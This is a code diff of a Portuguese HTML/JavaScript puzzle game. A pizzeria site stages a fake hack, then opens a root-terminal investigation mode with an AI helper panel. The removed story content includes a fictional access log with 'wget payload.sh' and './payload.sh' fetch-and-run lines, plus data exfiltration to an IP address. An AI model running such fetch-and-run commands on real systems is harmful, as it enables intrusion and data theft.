@@ -8,9 +8,45 @@
   *{box-sizing:border-box;margin:0;padding:0}
   html,body{height:100%;overflow-x:hidden}
   
+  /* DEVICE SELECTION */
+  .device-selector{
+    position:fixed;
+    top:0;
+    left:0;
+    width:100%;
+    height:100%;
+    background:linear-gradient(135deg,#1a1a2e,#16213e);
+    display:flex;
+    flex-direction:column;
+    align-items:center;
+    justify-content:center;
+    z-index:99999;
+    color:#fff;
+    font-family:'Segoe UI',sans-serif;
+  }
+  .device-selector h1{font-size:2.5rem;margin-bottom:40px;text-align:center;padding:0 20px}
+  .device-buttons{display:flex;gap:30px;flex-wrap:wrap;justify-content:center}
+  .device-btn{
+    padding:40px 60px;
+    font-size:1.5rem;
+    background:rgba(255,255,255,0.1);
+    border:2px solid rgba(255,255,255,0.3);
+    color:#fff;
+    cursor:pointer;
+    border-radius:12px;
+    transition:all 0.3s;
+    backdrop-filter:blur(10px);
+  }
+  .device-btn:hover{
+    background:rgba(255,255,255,0.2);
+    border-color:#0f0;
+    transform:scale(1.05);
+  }
+  .device-btn .icon{font-size:3rem;margin-bottom:12px}
+  
   /* SITE DA PIZZARIA */
   .pizzaria-site{
-    display:block;
+    display:none;
     background:#f8f0e0;
     min-height:100vh;
     font-family:Georgia,serif;
@@ -118,16 +154,6 @@
   }
   .btn-order:hover{background:#c62828}
   
-  .contact-section{
-    background:#fff;
-    padding:30px;
-    border-radius:8px;
-    box-shadow:0 2px 8px rgba(0,0,0,0.1);
-    margin-top:30px;
-  }
-  .contact-section h2{color:#d32f2f;margin-bottom:16px}
-  .contact-info{display:flex;flex-direction:column;gap:12px;font-size:1.1rem}
-  
   .footer{
     background:#2e2e2e;
     color:#fff;
@@ -195,254 +221,174 @@
     display:none;
     width:100vw;
     height:100vh;
-    background:#f5f0e8;
-    color:#2b1608;
-    font-family:'Segoe UI',Verdana,sans-serif;
-    overflow:hidden;
-  }
-  .taskbar{
-    position:fixed;
-    bottom:0;
-    left:0;
-    right:0;
-    height:40px;
-    background:linear-gradient(to bottom,#245edb,#1941a5);
-    display:flex;
-    align-items:center;
-    padding:0 8px;
-    gap:8px;
-    box-shadow:0 -2px 4px rgba(0,0,0,0.3);
-    z-index:10000;
-  }
-  .start-btn{
-    background:linear-gradient(to bottom,#3d8c3a,#2d6e2a);
-    color:#fff;
-    padding:6px 12px;
-    border-radius:4px;
-    cursor:pointer;
-    font-weight:bold;
-    border:1px solid #1a5018;
-  }
-  .taskbar-item{
-    background:rgba(255,255,255,0.15);
-    color:#fff;
-    padding:6px 12px;
-    border-radius:3px;
-    cursor:pointer;
-    font-size:12px;
-    border:1px solid rgba(255,255,255,0.2);
-  }
-  .taskbar-item.active{background:rgba(255,255,255,0.3)}
-  .time{margin-left:auto;color:#fff;font-size:12px}
-  
-  .desktop{
-    width:100%;
-    height:calc(100vh - 40px);
-    background:linear-gradient(135deg,#4a90e2,#2d5aa0);
-    padding:16px;
-    display:grid;
-    grid-template-columns:repeat(auto-fill,90px);
-    grid-auto-rows:90px;
-    gap:12px;
-    align-content:start;
-  }
-  .desktop-icon{
-    display:flex;
-    flex-direction:column;
-    align-items:center;
-    cursor:pointer;
-    padding:8px;
-    border-radius:4px;
-    color:#fff;
-    text-shadow:1px 1px 2px rgba(0,0,0,0.8);
-  }
-  .desktop-icon:hover{background:rgba(255,255,255,0.2)}
-  .icon-img{
-    width:48px;
-    height:48px;
-    margin-bottom:4px;
-    font-size:32px;
-    display:flex;
-    align-items:center;
-    justify-content:center;
-  }
-  .icon-label{font-size:11px;text-align:center;max-width:80px}
-  
-  .window{
-    position:absolute;
-    background:#fff;
-    border:2px solid #0054e3;
-    box-shadow:4px 4px 8px rgba(0,0,0,0.4);
-    min-width:400px;
-    min-height:300px;
-    display:none;
-    flex-direction:column;
-    z-index:100;
-  }
-  .window.active{z-index:1000}
-  .window-title{
-    background:linear-gradient(to bottom,#0997ff,#0053ee);
-    color:#fff;
-    padding:4px 8px;
-    font-weight:bold;
-    font-size:13px;
-    display:flex;
-    justify-content:space-between;
-    align-items:center;
-    cursor:move;
-    user-select:none;
-  }
-  .window-controls{display:flex;gap:4px}
-  .window-btn{
-    width:20px;
-    height:20px;
-    background:#c3c3c3;
-    border:1px solid #fff;
-    cursor:pointer;
-    display:flex;
-    align-items:center;
-    justify-content:center;
-    font-size:11px;
-    font-weight:bold;
-  }
-  .window-btn.close{background:#ff5f57}
-  .window-btn.minimize{background:#ffbd2e}
-  .window-content{
-    flex:1;
-    overflow:auto;
-    padding:12px;
-  }
-  
-  .file-list{display:flex;flex-direction:column;gap:4px}
-  .file-item{
-    padding:6px 8px;
-    cursor:pointer;
-    border-radius:3px;
-    display:flex;
-    gap:8px;
-  }
-  .file-item:hover{background:#e8e8e8}
-  .file-item.selected{background:#0078d7;color:#fff}
-  
-  .terminal{
-    background:#000;
+    background:#0a0a0a;
     color:#0f0;
     font-family:'Courier New',monospace;
-    padding:12px;
-    height:100%;
-    overflow-y:auto;
+    overflow:hidden;
+    position:relative;
+  }
+  
+  /* AI ASSISTANT */
+  .ai-assistant{
+    position:fixed;
+    bottom:20px;
+    right:20px;
+    width:350px;
+    background:rgba(0,20,0,0.95);
+    border:2px solid #0f0;
+    border-radius:8px;
+    padding:16px;
+    z-index:10000;
+    box-shadow:0 0 20px rgba(0,255,0,0.3);
+    display:none;
+  }
+  .ai-assistant.active{display:block}
+  .ai-assistant.disabled{
+    opacity:0.3;
+    pointer-events:none;
+  }
+  .ai-header{
+    display:flex;
+    align-items:center;
+    gap:12px;
+    margin-bottom:12px;
+    padding-bottom:8px;
+    border-bottom:1px solid #0f0;
+  }
+  .ai-avatar{
+    width:40px;
+    height:40px;
+    background:#0f0;
+    border-radius:50%;
+    display:flex;
+    align-items:center;
+    justify-content:center;
+    font-size:20px;
+    color:#000;
+    animation:pulse 2s infinite;
+  }
+  @keyframes pulse{
+    0%,100%{box-shadow:0 0 10px #0f0}
+    50%{box-shadow:0 0 20px #0f0,0 0 30px #0f0}
+  }
+  .ai-name{font-weight:bold;font-size:14px}
+  .ai-status{font-size:10px;opacity:0.7}
+  .ai-message{
     font-size:13px;
+    line-height:1.6;
+    margin-bottom:12px;
+  }
+  .ai-hint{
+    background:rgba(0,255,0,0.1);
+    padding:8px;
+    border-left:3px solid #0f0;
+    margin-top:8px;
+    font-size:12px;
+  }
+  
+  /* TERMINAL STYLE INTERFACE */
+  .terminal-interface{
+    width:100%;
+    height:100%;
+    padding:20px;
+    overflow-y:auto;
+    font-size:14px;
+  }
+  .terminal-line{
+    margin-bottom:4px;
     white-space:pre-wrap;
   }
+  .terminal-input-line{
+    display:flex;
+    gap:8px;
+    margin-top:8px;
+  }
+  .terminal-prompt{color:#0f0}
   .terminal-input{
+    flex:1;
     background:transparent;
     border:none;
     color:#0f0;
     font-family:inherit;
     font-size:inherit;
     outline:none;
-    width:calc(100% - 20px);
   }
   
-  .email-header{
-    background:#f0f0f0;
+  .file-explorer{
+    background:rgba(0,20,0,0.8);
+    border:1px solid #0f0;
     padding:12px;
-    border-bottom:1px solid #ccc;
-    margin-bottom:12px;
-  }
-  .email-field{display:flex;gap:8px;margin-bottom:4px;font-size:13px}
-  .email-field strong{min-width:80px}
-  
-  .log-entry{
-    font-family:'Courier New',monospace;
-    font-size:12px;
-    padding:4px 0;
-    border-bottom:1px solid #eee;
-  }
-  .log-time{color:#666;margin-right:12px}
-  .log-level{font-weight:bold;margin-right:12px}
-  .log-level.ERROR{color:#d00}
-  .log-level.WARN{color:#f80}
-  .log-level.INFO{color:#08f}
-  
-  .folder-tree{font-family:'Courier New',monospace;font-size:13px}
-  .folder-item{padding:4px;cursor:pointer;user-select:none}
-  .folder-item:hover{background:#e8e8e8}
-  .folder-item.selected{background:#0078d7;color:#fff}
-  .folder-children{margin-left:20px}
-  
-  .code-editor{
-    background:#1e1e1e;
-    color:#d4d4d4;
-    font-family:'Consolas','Courier New',monospace;
-    padding:12px;
-    height:100%;
-    overflow:auto;
-    font-size:13px;
-    white-space:pre;
-    line-height:1.5;
-  }
-  .code-keyword{color:#569cd6}
-  .code-string{color:#ce9178}
-  .code-comment{color:#6a9955}
-  
-  .progress-tracker{
-    position:fixed;
-    top:8px;
-    right:8px;
-    background:rgba(0,0,0,0.8);
-    color:#0f0;
-    padding:12px;
+    margin:12px 0;
     border-radius:4px;
-    font-family:'Courier New',monospace;
-    font-size:11px;
-    z-index:9998;
-    max-width:200px;
-    display:none;
   }
-  .progress-item{padding:2px 0}
-  .progress-item.found{color:#0f0}
-  .progress-item.hidden{color:#666}
+  .file-item-terminal{
+    padding:4px 8px;
+    cursor:pointer;
+    border-radius:2px;
+  }
+  .file-item-terminal:hover{background:rgba(0,255,0,0.1)}
   
-  .error-popup{
+  /* COUNTER ATTACK */
+  .crazy-mode{
+    animation:crazyAnim 0.1s infinite;
+  }
+  @keyframes crazyAnim{
+    0%{transform:translate(0,0) rotate(0deg);filter:hue-rotate(0deg)}
+    25%{transform:translate(-10px,10px) rotate(-5deg);filter:hue-rotate(90deg)}
+    50%{transform:translate(10px,-10px) rotate(5deg);filter:hue-rotate(180deg)}
+    75%{transform:translate(-10px,-10px) rotate(-5deg);filter:hue-rotate(270deg)}
+    100%{transform:translate(10px,10px) rotate(5deg);filter:hue-rotate(360deg)}
+  }
+  
+  .hacker-popup{
     position:fixed;
     top:50%;
     left:50%;
     transform:translate(-50%,-50%);
-    background:#c0c0c0;
-    border:2px solid #000;
-    padding:16px;
-    box-shadow:4px 4px 8px rgba(0,0,0,0.5);
-    z-index:10001;
-    min-width:320px;
+    background:#000;
+    border:3px solid #f00;
+    padding:30px;
+    z-index:99999;
+    box-shadow:0 0 50px rgba(255,0,0,0.8);
+    color:#f00;
+    font-family:'Courier New',monospace;
+    max-width:600px;
+    animation:shake 0.3s infinite;
   }
-  .error-title{
-    background:#000080;
-    color:#fff;
-    padding:4px 8px;
-    margin:-16px -16px 12px -16px;
-    font-weight:bold;
-    font-size:13px;
+  @keyframes shake{
+    0%,100%{transform:translate(-50%,-50%)}
+    25%{transform:translate(-48%,-52%)}
+    75%{transform:translate(-52%,-48%)}
   }
-  .error-content{display:flex;gap:12px;align-items:flex-start;margin-bottom:16px}
-  .error-icon{font-size:32px}
-  .error-buttons{display:flex;justify-content:center;gap:8px}
-  .error-btn{
-    padding:6px 24px;
-    background:#c0c0c0;
-    border:2px outset #fff;
-    cursor:pointer;
-    font-size:12px;
-  }
-  .error-btn:active{border-style:inset}
   
+  /* MOBILE ADAPTATIONS */
   @media(max-width:768px){
     .menu-grid{grid-template-columns:1fr}
-    .window{min-width:90vw;min-height:70vh}
+    .ai-assistant{
+      width:90%;
+      right:5%;
+      left:5%;
+    }
+    .device-btn{padding:30px 40px;font-size:1.2rem}
   }
 </style>
 </head>
 <body>
+
+<!-- DEVICE SELECTION -->
+<div class="device-selector" id="deviceSelector">
+  <h1>Selecione seu dispositivo</h1>
+  <div class="device-buttons">
+    <button class="device-btn" onclick="selectDevice('pc')">
+      <div class="icon">💻</div>
+      <div>Computador</div>
+    </button>
+    <button class="device-btn" onclick="selectDevice('mobile')">
+      <div class="icon">📱</div>
+      <div>Celular</div>
+    </button>
+  </div>
+</div>
 
 <!-- SITE NORMAL DA PIZZARIA -->
 <div class="pizzaria-site" id="pizzariaSite">
@@ -527,16 +473,6 @@
         </div>
       </div>
     </div>
-    
-    <div class="contact-section" id="contato">
-      <h2>Entre em Contato</h2>
-      <div class="contact-info">
-        <div>📞 Telefone: (85) 3234-5678</div>
-        <div>📱 WhatsApp: (85) 98765-4321</div>
-        <div>📍 Endereço: Rua da Massa, 45 - Centro</div>
-        <div>⏰ Horário: Seg-Dom 18h às 23h</div>
-      </div>
-    </div>
   </div>
   
   <div class="footer">
@@ -568,9 +504,6 @@
       Tentando recuperar sistema...<br>
       <span id="bsodCounter">0</span>% concluído
     </div>
-    <div style="margin-top:20px;font-size:0.9rem">
-      Aguarde enquanto o sistema tenta se recuperar do ataque...
-    </div>
   </div>
 </div>
 
@@ -579,35 +512,56 @@
 
 <!-- SISTEMA DE INVESTIGAÇÃO -->
 <div class="investigation-system" id="investigationSystem">
-  <div class="desktop" id="desktop"></div>
-  
-  <div class="taskbar">
-    <div class="start-btn">Iniciar</div>
-    <div id="taskbarItems"></div>
-    <div class="time" id="timeDisplay">00:00</div>
+  <div class="terminal-interface" id="terminalInterface">
+    <div id="terminalOutput"></div>
+    <div class="terminal-input-line">
+      <span class="terminal-prompt">root@pizzaria:~$</span>
+      <input type="text" class="terminal-input" id="terminalInput" autocomplete="off" />
+    </div>
   </div>
-  
-  <div class="progress-tracker" id="progressTracker">
-    <div style="margin-bottom:8px;font-weight:bold">PISTAS: <span id="clueCount">0</span>/7</div>
-    <div class="progress-item hidden" data-clue="email1">□ Email suspeito</div>
-    <div class="progress-item hidden" data-clue="log1">□ Log de acesso</div>
-    <div class="progress-item hidden" data-clue="code1">□ Código malicioso</div>
-    <div class="progress-item hidden" data-clue="doc1">□ Documento interno</div>
-    <div class="progress-item hidden" data-clue="cipher1">□ Mensagem cifrada</div>
-    <div class="progress-item hidden" data-clue="backup1">□ Backup corrompido</div>
-    <div class="progress-item hidden" data-clue="final">□ Identidade hacker</div>
+</div>
+
+<!-- AI ASSISTANT -->
+<div class="ai-assistant" id="aiAssistant">
+  <div class="ai-header">
+    <div class="ai-avatar">🤖</div>
+    <div>
+      <div class="ai-name">CORTEX AI</div>
+      <div class="ai-status" id="aiStatus">Sistema de Segurança Ativo</div>
+    </div>
+  </div>
+  <div class="ai-message" id="aiMessage">
+    Inicializando sistema de proteção...
   </div>
 </div>
 
 <script>
 // ==================== ESTADO DO JOGO ====================
 const gameState = {
-  phase: 'normal', // normal, hacking, investigation
+  phase: 'device_selection',
+  deviceType: null,
   cluesFound: new Set(),
   startTime: Date.now(),
   commandsExecuted: [],
-  hackProgress: 0
+  aiActive: false,
+  aiMessagesShown: [],
+  currentStep: 0,
+  hackerCounterAttack: false,
+  aiSacrificed: false
 };
+
+// ==================== SELEÇÃO DE DISPOSITIVO ====================
+function selectDevice(type) {
+  gameState.deviceType = type;
+  gameState.phase = 'normal';
+  
+  document.getElementById('deviceSelector').style.display = 'none';
+  document.getElementById('pizzariaSite').style.display = 'block';
+  
+  if (type === 'mobile') {
+    document.body.style.fontSize = '16px';
+  }
+}
 
 // ==================== INICIAR PEDIDO (TRIGGER DO HACK) ====================
 function iniciarPedido(pizza) {
@@ -615,8 +569,6 @@ function iniciarPedido(pizza) {
   
   gameState.phase = 'hacking';
   
-  // Mostrar loading falso
-  const site = document.getElementById('pizzariaSite');
   const btn = event.target;
   btn.textContent = 'Processando...';
   btn.disabled = true;
@@ -632,7 +584,6 @@ function iniciarPedido(pizza) {
 function iniciarSequenciaHack() {
   const site = document.getElementById('pizzariaSite');
   
-  // Fase 1: Pequenos glitches (2s)
   setTimeout(() => {
     site.classList.add('glitch');
     document.querySelectorAll('.pizza-card').forEach(card => {
@@ -640,7 +591,6 @@ function iniciarSequenciaHack() {
     });
   }, 2000);
   
-  // Fase 2: Texto corrompido (4s)
   setTimeout(() => {
     document.querySelectorAll('h1, h2, h3').forEach(el => {
       const text = el.textContent;
@@ -648,48 +598,14 @@ function iniciarSequenciaHack() {
     });
   }, 4000);
   
-  // Fase 3: Mais corrupção (6s)
   setTimeout(() => {
     site.classList.remove('glitch');
     site.classList.add('corrupted');
-    document.querySelectorAll('.btn-order').forEach(btn => {
-      btn.textContent = 'ACESSO_NEGADO';
-      btn.style.background = '#000';
-    });
   }, 6000);
   
-  // Fase 4: Mensagens de erro (8s)
-  setTimeout(() => {
-    mostrarErroPopup('Erro do Sistema', 'Falha ao conectar com servidor de pedidos.\n\nCódigo: 0xHACKED\nIP: 185.220.101.47');
-  }, 8000);
-  
-  // Fase 5: Segundo erro (10s)
-  setTimeout(() => {
-    mostrarErroPopup('ALERTA DE SEGURANÇA', 'Atividade suspeita detectada.\door ativo: backdoor.php\nFirewall: DESABILITADO\nExfiltração: EM PROGRESSO');
-  }, 10000);
-  
-  // Fase 6: Tela azul (12s)
   setTimeout(() => {
     mostrarBSOD();
-  }, 12000);
-}
-
-function mostrarErroPopup(titulo, mensagem) {
-  const popup = document.createElement('div');
-  popup.className = 'error-popup';
-  popup.innerHTML = `
-    <div class="error-title">${titulo}</div>
-    <div class="error-content">
-      <div class="error-icon">⚠️</div>
-      <div style="flex:1;white-space:pre-wrap">${mensagem}</div>
-    </div>
-    <div class="error-buttons">
-      <button class="error-btn" onclick="this.closest('.error-popup').remove()">OK</button>
-    </div>
-  `;
-  document.body.appendChild(popup);
-  
-  setTimeout(() => popup.remove(), 4000);
+  }, 8000);
 }
 
 function mostrarBSOD() {
@@ -722,30 +638,17 @@ function iniciarBootSequence() {
   const bootMessages = [
     "SISTEMA OPERACIONAL PIZZARIA v3.14",
     "Carregando kernel...",
-    "Inicializando drivers...",
     "",
-    "[OK] CPU: Intel Core i3-2100 @ 3.10GHz",
+    "[OK] CPU: Intel Core i3-2100",
     "[OK] RAM: 4096 MB",
-    "[OK] HDD: 500 GB SATA",
-    "",
-    "Verificando integridade do sistema...",
-    "...",
-    "[AVISO] Checksums não correspondem para 47 arquivos",
-    "[ERRO] Último login: data/hora corrompida",
-    "[AVISO] Processo desconhecido detectado (PID: 6661)",
+    "[ERRO] Checksums não correspondem",
     "[ERRO] Backdoor detectado: backdoor.php",
-    "[ERRO] Firewall desabilitado por invasor",
-    "[ERRO] Dados exfiltrados: 2.3 GB para 185.220.101.47",
+    "[ERRO] Firewall desabilitado",
+    "[ERRO] Dados exfiltrados: 2.3 GB",
     "",
-    "Tentando recuperar do último checkpoint...",
-    "Restaurando sistema de arquivos...",
+    "Iniciando modo de recuperação...",
     "",
-    "[OK] Sistema inicializado em modo de recuperação",
-    "Bem-vindo ao Sistema Interno da Pizzaria do Luiz",
-    "",
-    "ALERTA: Sistema foi comprometido. Inicie investigação imediatamente.",
-    "",
-    "Iniciando interface gráfica..."
+    "Sistema comprometido. Acesso root necessário."
   ];
   
   let lineIndex = 0;
@@ -764,8 +667,7 @@ function iniciarBootSequence() {
     bootScreen.scrollTop = bootScreen.scrollHeight;
     lineIndex++;
     
-    const delay = line === '' ? 100 : (line.startsWith('[') ? 200 : 300);
-    setTimeout(typeLine, delay);
+    setTimeout(typeLine, line === '' ? 100 : 250);
   }
   
   typeLine();
@@ -775,617 +677,471 @@ function iniciarBootSequence() {
 function iniciarSistemaInvestigacao() {
   gameState.phase = 'investigation';
   document.getElementById('investigationSystem').style.display = 'block';
-  document.getElementById('progressTracker').style.display = 'block';
   
-  inicializarDesktop();
-  atualizarRelogio();
-  setInterval(atualizarRelogio, 1000);
+  addTerminalLine('Sistema iniciado em modo de recuperação.');
+  addTerminalLine('Acesso root obtido.');
+  addTerminalLine('');
+  addTerminalLine('Digite "help" para ajuda.');
+  addTerminalLine('');
+  
+  document.getElementById('terminalInput').focus();
+  document.getElementById('terminalInput').addEventListener('keydown', handleTerminalInput);
+  
+  setTimeout(() => {
+    iniciarAI();
+  }, 3000);
 }
 
-function atualizarRelogio() {
-  const now = new Date();
-  const h = String(now.getHours()).padStart(2, '0');
-  const m = String(now.getMinutes()).padStart(2, '0');
-  document.getElementById('timeDisplay').textContent = `${h}:${m}`;
+function addTerminalLine(text, color = '#0f0') {
+  const output = document.getElementById('terminalOutput');
+  const line = document.createElement('div');
+  line.className = 'terminal-line';
+  line.style.color = color;
+  line.textContent = text;
+  output.appendChild(line);
+  output.scrollTop = output.scrollHeight;
 }
 
-function inicializarDesktop() {
-  const desktop = document.getElementById('desktop');
-  const icons = [
-    {name: 'Emails', icon: '📧', action: () => abrirEmails()},
-    {name: 'Arquivos', icon: '📁', action: () => abrirArquivos()},
-    {name: 'Logs', icon: '📊', action: () => abrirLogs()},
-    {name: 'Terminal', icon: '⌨️', action: () => abrirTerminal()},
-    {name: 'Backups', icon: '💾', action: () => abrirBackups()},
-    {name: 'Código', icon: '📝', action: () => abrirCodigo()},
-    {name: 'Documentos', icon: '📄', action: () => abrirDocumentos()},
-    {name: 'Ajuda', icon: '❓', action: () => abrirAjuda()}
-  ];
+function handleTerminalInput(e) {
+  if (e.key !== 'Enter') return;
   
-  icons.forEach(iconData => {
-    const icon = document.createElement('div');
-    icon.className = 'desktop-icon';
-    icon.innerHTML = `
-      <div class="icon-img">${iconData.icon}</div>
-      <div class="icon-label">${iconData.name}</div>
-    `;
-    icon.addEventListener('dblclick', iconData.action);
-    desktop.appendChild(icon);
-  });
-}
-
-let windowZIndex = 100;
-let windows = [];
-
-function criarJanela(titulo, conteudo, largura = 600, altura = 400) {
-  const win = document.createElement('div');
-  win.className = 'window';
-  win.style.width = largura + 'px';
-  win.style.height = altura + 'px';
-  win.style.left = (100 + windows.length * 30) + 'px';
-  win.style.top = (80 + windows.length * 30) + 'px';
+  const input = e.target;
+  const cmd = input.value.trim();
+  input.value = '';
   
-  win.innerHTML = `
-    <div class="window-title">
-      <span>${titulo}</span>
-      <div class="window-controls">
-        <div class="window-btn minimize">_</div>
-        <div class="window-btn close">×</div>
-      </div>
-    </div>
-    <div class="window-content">${conteudo}</div>
-  `;
+  if (!cmd) return;
   
-  document.getElementById('investigationSystem').appendChild(win);
-  windows.push(win);
+  addTerminalLine('root@pizzaria:~$ ' + cmd, '#0f0');
+  executarComando(cmd);
   
-  const titleBar = win.querySelector('.window-title');
-  tornarArrastavel(win, titleBar);
-  
-  win.querySelector('.close').onclick = () => {
-    win.style.display = 'none';
-    atualizarTaskbar();
-  };
-  
-  win.querySelector('.minimize').onclick = () => {
-    win.style.display = 'none';
-    atualizarTaskbar();
-  };
-  
-  win.onclick = () => {
-    windows.forEach(w => w.classList.remove('active'));
-    win.classList.add('active');
-    win.style.zIndex = ++windowZIndex;
-  };
-  
-  win.style.display = 'flex';
-  win.style.zIndex = ++windowZIndex;
-  win.classList.add('active');
-  
-  atualizarTaskbar();
-  return win;
-}
-
-function tornarArrastavel(elemento, handle) {
-  let pos1 = 0, pos2 = 0, pos3 = 0, pos4 = 0;
-  handle.onmousedown = iniciarArraste;
-  
-  function iniciarArraste(e) {
-    e.preventDefault();
-    pos3 = e.clientX;
-    pos4 = e.clientY;
-    document.onmouseup = pararArraste;
-    document.onmousemove = arrastar;
-  }
-  
-  function arrastar(e) {
-    e.preventDefault();
-    pos1 = pos3 - e.clientX;
-    pos2 = pos4 - e.clientY;
-    pos3 = e.clientX;
-    pos4 = e.clientY;
-    elemento.style.top = (elemento.offsetTop - pos2) + 'px';
-    elemento.style.left = (elemento.offsetLeft - pos1) + 'px';
-  }
-  
-  function pararArraste() {
-    document.onmouseup = null;
-    document.onmousemove = null;
-  }
-}
-
-function atualizarTaskbar() {
-  const taskbarItems = document.getElementById('taskbarItems');
-  taskbarItems.innerHTML = '';
-  
-  windows.forEach(win => {
-    const titulo = win.querySelector('.window-title span').textContent;
-    const item = document.createElement('div');
-    item.className = 'taskbar-item';
-    if (win.style.display === 'flex') item.classList.add('active');
-    item.textContent = titulo;
-    item.onclick = () => {
-      if (win.style.display === 'none') {
-        win.style.display = 'flex';
-        win.style.zIndex = ++windowZIndex;
-      }
-      windows.forEach(w => w.classList.remove('active'));
-      win.classList.add('active');
-    };
-    taskbarItems.appendChild(item);
-  });
-}
-
-// ==================== EMAILS ====================
-function abrirEmails() {
-  const conteudo = `
-    <div style="display:flex;height:100%">
-      <div style="width:200px;border-right:1px solid #ccc;padding:8px;overflow-y:auto">
-        <h3 style="margin-bottom:12px">Caixa de Entrada</h3>
-        <div class="file-list" id="emailList"></div>
-      </div>
-      <div style="flex:1;padding:12px;overflow-y:auto" id="emailContent">
-        <p style="color:#999">Selecione um email</p>
-      </div>
-    </div>
-  `;
-  
-  const win = criarJanela('📧 Emails', conteudo, 800, 500);
-  
-  const emails = [
-    {
-      from: 'ti@pizzariadoluiz.com.br',
-      to: 'gerencia@pizzariadoluiz.com.br',
-      subject: 'RE: Atualização do sistema',
-      date: '15/10/2024 14:32',
-      body: `Prezado Luiz,\n\nInstalei as atualizações mas notei:\n\n- Processo desconhecido consumindo 78% CPU\n- Conexões para IP: 185.220.101.47\n- Arquivos modificados em /var/www/admin/\n\nRecomendo verificação urgente!\n\nCarlos - TI`,
-      clue: 'email1'
-    },
-    {
-      from: 'marcos.silva@pizzariadoluiz.com.br',
-      to: 'luiz@pizzariadoluiz.com.br',
-      subject: 'Sobre a demissão',
-      date: '10/09/2024 16:45',
-      body: `Luiz,\n\nNão acredito que me demitiu depois de 8 anos.\nEu construí TUDO do zero.\n\nVocê vai se arrepender.\nEu tenho acesso a TUDO.\nCada linha de código, cada senha, cada backup.\n\nVocê vai entender o que perdeu.\n\nMarcos Silva\nEx-Desenvolvedor Sênior`,
-      clue: 'email1'
-    },
-    {
-      from: 'noreply@sistema.local',
-      to: 'admin@pizzariadoluiz.com.br',
-      subject: '[ALERTA] Acesso não autorizado',
-      date: '16/10/2024 03:47',
-      body: `ALERTA DE SEGURANÇA\n\n[TIMESTAMP: 2024-10-16 03:47:22]\n\nIP: 185.220.101.47\nLocalização: Tor (Alemanha)\nArquivos acessados: 127\nDados exfiltrados: 2.3 GB\n\nFirewall: DESABILITADO\n\nInvestigue imediatamente!`,
-      clue: 'email1'
-    }
-  ];
-  
-  const emailList = win.querySelector('#emailList');
-  emails.forEach(email => {
-    const item = document.createElement('div');
-    item.className = 'file-item';
-    item.innerHTML = `<div style="font-size:10px">${email.date.split(' ')[0]}</div><div style="flex:1;font-size:12px;font-weight:bold">${email.subject}</div>`;
-    item.onclick = () => {
-      emailList.querySelectorAll('.file-item').forEach(i => i.classList.remove('selected'));
-      item.classList.add('selected');
-      mostrarEmail(email, win);
-    };
-    emailList.appendChild(item);
-  });
-}
-
-function mostrarEmail(email, win) {
-  const content = win.querySelector('#emailContent');
-  content.innerHTML = `
-    <div class="email-header">
-      <div class="email-field"><strong>De:</strong> ${email.from}</div>
-      <div class="email-field"><strong>Para:</strong> ${email.to}</div>
-      <div class="email-field"><strong>Assunto:</strong> ${email.subject}</div>
-      <div class="email-field"><strong>Data:</strong> ${email.date}</div>
-    </div>
-    <div style="white-space:pre-wrap;line-height:1.6">${email.body}</div>
-  `;
-  if (email.clue) encontrarPista(email.clue);
-}
-
-// ==================== ARQUIVOS ====================
-function abrirArquivos() {
-  const conteudo = `
-    <div style="display:flex;height:100%">
-      <div style="width:250px;border-right:1px solid #ccc;padding:8px;overflow-y:auto">
-        <div class="folder-tree" id="folderTree"></div>
-      </div>
-      <div style="flex:1;padding:12px;overflow-y:auto" id="fileContent">
-        <p style="color:#999">Selecione um arquivo</p>
-      </div>
-    </div>
-  `;
-  
-  const win = criarJanela('📁 Arquivos', conteudo, 800, 500);
-  
-  const arquivos = {
-    'Sistema': {
-      '.secret_note': `Nota pessoal - Marcos Silva\n\nHoje é meu último dia. 8 anos jogados fora.\n\nLuiz acha que pode me substituir?\nVamos ver como se sai sem mim.\n\nDeixei um presente no código.\nTimer: 16/10/2024 às 02:00\n\nAcesso: 185.220.101.47 (Tor)\nChave: RevengePizza2024\n\nEle vai aprender a valorizar.\n\nMensagem cifrada:\nTWFyY29zU2lsdmFSZXZlbmdlMjAyNA==`,
-      'access.log': `[2024-10-15 23:48] LOGIN root from 185.220.101.47 - SUCCESS\n[2024-10-16 00:15] FILE_ACCESS /var/www/admin/users.db\n[2024-10-16 02:12] COMMAND_EXEC 'wget payload.sh'\n[2024-10-16 02:13] COMMAND_EXEC './payload.sh'\n[2024-10-16 03:47] FIREWALL DISABLED\n[2024-10-16 03:48] DATA_EXFIL 2.3GB to 185.220.101.47`
-    }
-  };
-  
-  const tree = win.querySelector('#folderTree');
-  Object.keys(arquivos).forEach(pasta => {
-    const div = document.createElement('div');
-    div.innerHTML = `<div class="folder-item">📁 ${pasta}</div>`;
-    tree.appendChild(div);
-    
-    Object.keys(arquivos[pasta]).forEach(arquivo => {
-      const fileDiv = document.createElement('div');
-      fileDiv.className = 'folder-item';
-      fileDiv.style.marginLeft = '20px';
-      fileDiv.innerHTML = `📄 ${arquivo}`;
-      fileDiv.onclick = () => {
-        tree.querySelectorAll('.folder-item').forEach(i => i.classList.remove('selected'));
-        fileDiv.classList.add('selected');
-        win.querySelector('#fileContent').innerHTML = `<h3>${arquivo}</h3><hr style="margin:12px 0"><pre style="white-space:pre-wrap;font-family:monospace">${arquivos[pasta][arquivo]}</pre>`;
-        if (arquivo === '.secret_note') encontrarPista('cipher1');
-        if (arquivo === 'access.log') encontrarPista('log1');
-      };
-      tree.appendChild(fileDiv);
-    });
-  });
-}
-
-// ==================== LOGS ====================
-function abrirLogs() {
-  const conteudo = `
-    <h3>Logs do Servidor - Últimas 48h</h3>
-    <hr style="margin:12px 0">
-    <div id="serverLogs"></div>
-  `;
-  
-  const win = criarJanela('📊 Logs', conteudo, 700, 500);
-  
-  const logs = [
-    {time: '15/10 23:48', level: 'WARN', msg: 'Login SSH de IP desconhecido: 185.220.101.47'},
-    {time: '16/10 00:15', level: 'WARN', msg: 'Acesso a arquivos sensíveis detectado'},
-    {time: '16/10 02:12', level: 'ERROR', msg: 'Execução de script externo detectada'},
-    {time: '16/10 02:13', level: 'ERROR', msg: 'Modificação em admin_panel.php'},
-    {time: '16/10 03:47', level: 'ERROR', msg: 'Firewall desabilitado remotamente'},
-    {time: '16/10 03:48', level: 'ERROR', msg: 'Transferência massiva: 2.3GB para IP externo'}
-  ];
-  
-  const logsDiv = win.querySelector('#serverLogs');
-  logs.forEach(log => {
-    const div = document.createElement('div');
-    div.className = 'log-entry';
-    div.innerHTML = `<span class="log-time">${log.time}</span><span class="log-level ${log.level}">[${log.level}]</span><span>${log.msg}</span>`;
-    logsDiv.appendChild(div);
-  });
-  
